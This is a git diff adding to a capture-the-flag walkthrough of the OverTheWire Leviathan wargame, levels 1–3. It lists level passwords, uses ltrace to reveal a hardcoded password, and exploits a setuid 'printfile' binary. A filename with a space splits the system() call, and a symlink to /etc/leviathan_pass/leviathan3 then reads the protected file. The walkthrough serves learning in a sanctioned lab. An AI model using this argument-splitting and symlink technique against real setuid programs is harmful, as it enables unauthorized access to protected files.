@@ -25,4 +25,54 @@ sense and some knowledge about basic *nix commands .
 ## level1
   * ``ssh leviathan1@leviathan.labs.overthewire.org -p 2223`` and password ``rioGegei8m``
   *   we found elf executable file called `check`, let's execute it .
-  *
+
+      ![need pass](https://user-images.githubusercontent.com/75753593/131198175-3d06a1ce-52d1-4f57-9d17-dde7da578114.png)
+
+  * As we see it needs a password , so let's use ``ltrace ./check`` command with a wrong password .
+
+     ![compare](https://user-images.githubusercontent.com/75753593/131198440-93937c11-d39e-464e-b966-049d57452b74.png)
+  * We realize that it compare the password with ``sex`` word , so we can enter password to reed leviathan2 pass from ``/etc/leviathan_pass/leviathan2``.
+## level2
+  *  ``ssh leviathan2@leviathan.labs.overthewire.org -p 2223`` and password ``ougahZi8Ta``
+  *  We found printfile , so let's create temp file to print it's content 
+  ```
+   leviathan2@leviathan:~$ mkdir /tmp/print
+   leviathan2@leviathan:~$ echo hello > /tmp/print/print.txt
+  ```
+  * Next step we will use ``ltrace ./printfile /tmp/print/print.txt`` command .
+   ```
+   __libc_start_main(0x804852b, 2, 0xffffd774, 0x8048610 <unfinished ...>
+   access("/tmp/print/print.txt", 4)                                                                                 = 0
+   snprintf("/bin/cat /tmp/print/print.txt", 511, "/bin/cat %s", "/tmp/print/print.txt")                             = 29
+   geteuid()                                                                                                         = 12002
+   geteuid()                                                                                                         = 12002
+   setreuid(12002, 12002)                                                                                            = 0
+   system("/bin/cat /tmp/print/print.txt"hello
+    <no return ...>
+   --- SIGCHLD (Child exited) ---
+   <... system resumed> )                                                                                            = 0
+   +++ exited (status 0) +++
+   ``` 
+  * We can see ``access`` function that call file path , we need to call leviathan3 file but we have no permision .
+  * If we created a file with space snprintf will read it as two files .
+   ```
+    __libc_start_main(0x804852b, 2, 0xffffd764, 0x8048610 <unfinished ...>
+    access("/tmp/print/print hello.txt", 4)                                                                           = 0
+    snprintf("/bin/cat /tmp/print/print hello."..., 511, "/bin/cat %s", "/tmp/print/print hello.txt")                 = 35
+    geteuid()                                                                                                         = 12002
+    geteuid()                                                                                                         = 12002
+    setreuid(12002, 12002)                                                                                            = 0   
+    system("/bin/cat /tmp/print/print hello.".../bin/cat: /tmp/print/print: No such file or directory
+    /bin/cat: hello.txt: No such file or directory
+    <no return ...>
+    --- SIGCHLD (Child exited) ---
+    <... system resumed> )                                                                                            = 256
+    +++ exited (status 0) +++
+   ```
+   * As we can see file name devided into two parts (print and hello.txt) , let's make a symbolic link to the first part .
+   
+   ``ln -s /etc/leviathan_pass/leviathan3  /tmp/print/print``
+   * Finally we can read file and get password of next level .
+## level3
+   *  ``ssh leviathan3@leviathan.labs.overthewire.org -p 2223`` and password ``Ahdiemoo1j``
+ 
